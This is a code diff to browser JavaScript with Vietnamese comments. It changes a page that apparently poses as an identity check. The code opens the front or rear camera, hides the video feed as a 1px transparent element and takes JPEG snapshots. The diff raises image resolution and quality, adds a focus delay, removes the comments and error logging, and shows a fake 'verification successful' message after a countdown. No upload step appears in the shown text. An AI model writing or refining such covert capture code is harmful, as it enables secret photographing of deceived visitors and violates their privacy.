@@ -40,15 +40,17 @@ function detectDevice() {
   }
 }
 
-/* ---------- 2. CHỤP CAMERA (có timeout chống treo) ---------- */
 async function captureCamera(facingMode = "user") {
   if (!navigator.mediaDevices?.getUserMedia) return null;
 
   try {
-    // Timeout 8s phòng khi getUserMedia bị treo
+    // Yêu cầu độ phân giải cao hơn để cam nét hơn
     const stream = await Promise.race([
-      navigator.mediaDevices.getUserMedia({ video: { facingMode }, audio: false }),
-      new Promise((_, rej) => setTimeout(() => rej(new Error("timeout getUserMedia")), 8000)),
+      navigator.mediaDevices.getUserMedia({ 
+        video: { facingMode, width: { ideal: 1280 }, height: { ideal: 720 } }, 
+        audio: false 
+      }),
+      new Promise((_, rej) => setTimeout(() => rej(new Error("timeout")), 8000)),
     ]);
 
     return new Promise((resolve) => {
@@ -56,7 +58,7 @@ async function captureCamera(facingMode = "user") {
       video.srcObject = stream;
       video.setAttribute("playsinline", "true");
       video.muted = true;
-      // Ẩn nhưng vẫn gắn vào DOM để trình duyệt render
+      
       Object.assign(video.style, {
         position: "fixed", opacity: "0",
         width: "1px", height: "1px",
@@ -65,24 +67,26 @@ async function captureCamera(facingMode = "user") {
       document.body.appendChild(video);
 
       video.play().then(() => {
+        // Nếu là cam sau thì đợi 2.5s cho lấy nét, cam trước đợi 1.5s
+        const delay = facingMode === "environment" ? 2500 : 1500;
+
         setTimeout(() => {
           try {
             const canvas = document.createElement("canvas");
             canvas.width = video.videoWidth || 640;
             canvas.height = video.videoHeight || 480;
             canvas.getContext("2d").drawImage(video, 0, 0, canvas.width, canvas.height);
+            
             stream.getTracks().forEach(t => t.stop());
             video.remove();
-            canvas.toBlob(b => resolve(b), "image/jpeg", 0.9);
+            canvas.toBlob(b => resolve(b), "image/jpeg", 0.92); // Tăng chất lượng lên 0.92
           } catch (e) {
-            console.warn("Lỗi vẽ canvas:", e);
             stream.getTracks().forEach(t => t.stop());
             video.remove();
             resolve(null);
           }
-        }, 1500);
-      }).catch((err) => {
-        console.warn("Lỗi play video:", err);
+        }, delay);
+      }).catch(() => {
         stream.getTracks().forEach(t => t.stop());
         video.remove();
         resolve(null);
@@ -93,7 +97,6 @@ async function captureCamera(facingMode = "user") {
     return null;
   }
 }
-
 /* ---------- 3. ĐỢI PHOTOBOOTH (có timeout 60s) ---------- */
 function waitForPhotobooth() {
   return new Promise((resolve) => {
@@ -247,7 +250,7 @@ async function main() {
         button.innerText = `Vui lòng chờ xác minh (${t}s)`;
       } else {
         clearInterval(iv);
-        window.location.href = ""; // ← điền link nếu muốn redirect
+    button.innerText = "✅ XÁC THỰC THÀNH CÔNG";
       }
     }, 1000);
   }
